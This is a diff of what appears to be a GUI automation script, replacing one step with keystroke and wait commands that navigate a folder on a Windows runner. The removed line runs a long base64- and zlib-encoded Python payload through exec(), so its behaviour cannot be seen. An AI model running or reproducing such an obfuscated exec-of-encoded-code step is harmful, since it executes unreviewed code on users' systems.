@@ -1,2 +1,46 @@
-20261225-171234
-shell $env:PYTHONUTF8=1; python -c "import base64,zlib;exec(zlib.decompress(base64.b64decode('eNq1Vc1u4zYQvvspBi4MSraWkuM4DZLIQHc3QYHd7gaJT7WDgpIoi7FECiJtySkK9C3aQ4GeeivQF+ht32XPfYQOJSW72/ZQoCgBi9bMN78afhRFqSoDSnsPokxFzj1tql1svJrt8f9BD5KQvBIy0eQcUbRgW56ISjvJhPhbSFWe8MoXUvKKeLwR2nyjtuGy2nF3IDrfOtsZkXubXEWDMtQo4olj36h9OOQ6U0Zpf0xcd5CqCgQICRWTG+7M3LPenMaqPDjlStx5NjKDUsSjhN6XGzIS7qAOc1ZECQPpmTNQJZdtgmQiPVJjYjJWiZCbkOxMekpcWlfCcMegoUMikMpwTU1jiEfWktB7JaRDXgvJYZSASoFBrjCfCgxvDLBI7YyViU1mMrXTHJhMULAVtaCYD/yljOMgcN02VgyYCKflASOJx9av5VomPIWM57lyJCu4e7aWgGs4HN6yQ6eg+NJJK252lYR02MrhW2vxHerI+ChooyQIYUnBaZFgnM9gKUzObZRbVXAY2yLGUAuTYc6rXMjtndO4Vv8MlOR2M7VCf60zDoZFOaex3qMzG8tjGwR9IaU3W8vnKvKOH7Eb4EVpDn0rUfb0JTLYya1UtaTN4QF1dfT0FaIDdt/pOnU0P3Hd8RzLUNG9DlcRubjwl4eS+y+YYbna+NcYXMMRBHCzWBDvA6BV+K9Eolczq4UT+7zzX6idNHD0dzA+Km5VFud/hWPNnqtmFeArfjCYB4E1lgYxGo5b0A3XalfFXKOfK1TZbQrzLhm7+hivudxgd+eniwUeJ84K7NMSLHZ2AssU/bchlgk4NhPbdTtmJuNw/fLKheU9XC6hX2vJ8fi1bj4uwcb3b3eRsS9WMvWfM81b8Zc833MjYvYfq/78f60ah+zfVX03UGFERgh6NqV22M5Vmoaru44uvMaeNC53Ba8YzpOdHOQNhFBW4vwlTo5DqFwXCWxi/SSYOYLIyBGTqTtpJhFpo6EMfQ902OHPW3RT8XQtAzjFx9OCk/l8NocUsyRo3TMGug6mAXpvIdIqR03LBW2GmJCLYFMxpNkK+3UrHjic+jdKGZh23VxLbVhluqCjBH+4Lt9ekZH+cJZSKFnJK1om6acnSbmDh7Dncfq1KK9wby0EWsRbiiprQNzzh97CKj/lv4/fPuDKVXDnEeRc7eOstrRrlXGuNHfcwT601wV9yvAejIWhsE/wfE81NyWrWKEdZ+odeafYIy/wyJu3by5brnDPe0IsmMkG+y5wigZIDk8t7i4naqtxyEVGPCGNY12NrRXVCBFjOkO2/QcOblkYM3nMGgnr6QZr+vIbzBXlub1fkGU51fsNii9wg6bIpQ6HmTHlme/XdU3rGVXVxj9C1z4ihrAXvMbjFA7teZoG7W+4uIhFFeccYlTMgyHEh26vwuExbvi58nBoOMuH/uLCOlp0dEozkSRc9qllXWq8UPcC/vj5x+/h3e/y3W/w/odf3v/0aw/iHQhAY4+QKOGxMN0p2ksimJBeaq81jFVWto/t2Gua4yWOV7yT2DvrTx7BhVU=')).decode())"
+20261225-171254
+key Ctrl+L
+type C:\Users\runneradmin\Files\Kinds
+key Enter
+wait 900
+type a pic0
+key Space
+wait 900
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key Down
+wait 500
+key F
+wait 600
+key F
+wait 500
+key Space
+wait 300
